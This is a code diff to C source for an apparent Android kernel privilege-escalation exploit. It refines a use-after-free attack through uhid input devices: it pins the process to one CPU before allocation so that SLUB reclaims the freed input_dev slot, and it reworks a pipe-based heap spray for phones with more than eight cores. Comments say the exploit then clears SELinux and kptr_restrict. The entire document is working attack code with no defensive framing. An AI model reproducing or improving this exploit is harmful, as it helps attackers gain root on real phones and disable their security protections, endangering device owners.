@@ -68,9 +68,9 @@ static void cpus_ensure(void)
     }
 }
 
-/* Keep destroy, the spray and the pad report on one CPU when the phone
- * has cores the old 0..7 loop never touched. Eight-core phones keep the
- * spread that already lands the store. */
+/* Pin before the input_dev is allocated. SLUB only fast-frees onto the
+ * CPU that allocates, so pinning at destroy left the object on another
+ * core while the spray filled CPU 0. Eight-core phones are not pinned. */
 static int pin_reclaim(cpu_set_t *saved)
 {
     cpu_set_t one;
@@ -305,15 +305,36 @@ static void spray_drain(void)
     }
 }
 
+static int spray_on_cpu(int cpu, long count, long *done, const unsigned char *buf)
+{
+    cpu_set_t one;
+
+    if (count <= 0)
+        return 0;
+    CPU_ZERO(&one);
+    CPU_SET(cpu, &one);
+    if (sched_setaffinity(0, sizeof(one), &one) != 0)
+        return -1;
+    for (long k = 0; k < count; k++) {
+        int p = (int)((*done + k) % SPRAY_PAIRS);
+
+        if (write(spray_fd[p][0], buf, SPRAY_LEN) != (ssize_t)SPRAY_LEN)
+            return -1;
+    }
+    *done += count;
+    return 0;
+}
+
 static int spray_fire(long n, const unsigned char *buf)
 {
-    cpu_set_t saved, one;
+    cpu_set_t saved;
     int ids[CVE_CPU_CAP];
     int ncpu = 0;
     long done = 0;
 
     if (n <= 0)
         return 0;
+    cpus_ensure();
     if (sched_getaffinity(0, sizeof(saved), &saved) < 0)
         return -1;
     for (int c = 0; c < CPU_SETSIZE && ncpu < CVE_CPU_CAP; c++) {
@@ -322,26 +343,34 @@ static int spray_fire(long n, const unsigned char *buf)
     }
     if (ncpu == 0)
         return -1;
-    for (int i = 0; i < ncpu; i++) {
-        long count = n / ncpu + (i < (n % ncpu) ? 1 : 0);
+    /* Pinned to one core on a larger phone: the whole spray belongs on
+     * that core, and the other cores still get a share in case SLUB took
+     * the slow path. An 8-core affinity keeps the even split. */
+    if (ncpu == 1 && g_nonline > ncpu) {
+        long share = n / 8;
 
-        if (count <= 0)
-            continue;
-        CPU_ZERO(&one);
-        CPU_SET(ids[i], &one);
-        if (sched_setaffinity(0, sizeof(one), &one) != 0) {
+        if (spray_on_cpu(ids[0], n, &done, buf) != 0) {
             sched_setaffinity(0, sizeof(saved), &saved);
             return -1;
         }
-        for (long k = 0; k < count; k++) {
-            int p = (int)((done + k) % SPRAY_PAIRS);
-
-            if (write(spray_fd[p][0], buf, SPRAY_LEN) != (ssize_t)SPRAY_LEN) {
+        for (int i = 0; i < g_nonline && share > 0; i++) {
+            if (g_oncpu[i] == ids[0])
+                continue;
+            if (spray_on_cpu(g_oncpu[i], share, &done, buf) != 0) {
                 sched_setaffinity(0, sizeof(saved), &saved);
                 return -1;
             }
         }
-        done += count;
+        sched_setaffinity(0, sizeof(saved), &saved);
+        return 0;
+    }
+    for (int i = 0; i < ncpu; i++) {
+        long count = n / ncpu + (i < (n % ncpu) ? 1 : 0);
+
+        if (spray_on_cpu(ids[i], count, &done, buf) != 0) {
+            sched_setaffinity(0, sizeof(saved), &saved);
+            return -1;
+        }
     }
     sched_setaffinity(0, sizeof(saved), &saved);
     return done == n ? 0 : -1;
@@ -1141,6 +1170,11 @@ static int exploit_main(int argc, char **argv)
     fp2 = uhid_open();
     if (ft < 0 || fp < 0 || ft1 < 0 || fp1 < 0 || ft2 < 0 || fp2 < 0)
         return 1;
+    printf("[ch] cpus allowed=%d\n", g_nonline);
+    if (pin_reclaim(&reclaim_saved) == 0) {
+        reclaim_pinned = 1;
+        printf("[ch] reclaim pinned to cpu %d before alloc\n", g_reclaim_cpu);
+    }
     trace_clear();
     wr(TR "/tracing_on", "1");
     uhid_create(ft, "ch-touch0", "p1/touch", 0x1101, rdesc_touch,
@@ -1210,11 +1244,6 @@ static int exploit_main(int argc, char **argv)
      * store.  The fake is primed so the following pad report lands in the
      * freed input_dev slot; SELinux and kptr_restrict are cleared next. */
     printf("[ch] pre-window: destroy + control store\n");
-    printf("[ch] cpus allowed=%d\n", g_nonline);
-    if (pin_reclaim(&reclaim_saved) == 0) {
-        reclaim_pinned = 1;
-        printf("[ch] reclaim pinned to cpu %d\n", g_reclaim_cpu);
-    }
     uhid_destroy(ft);
     close(ft);
     ft = -1;
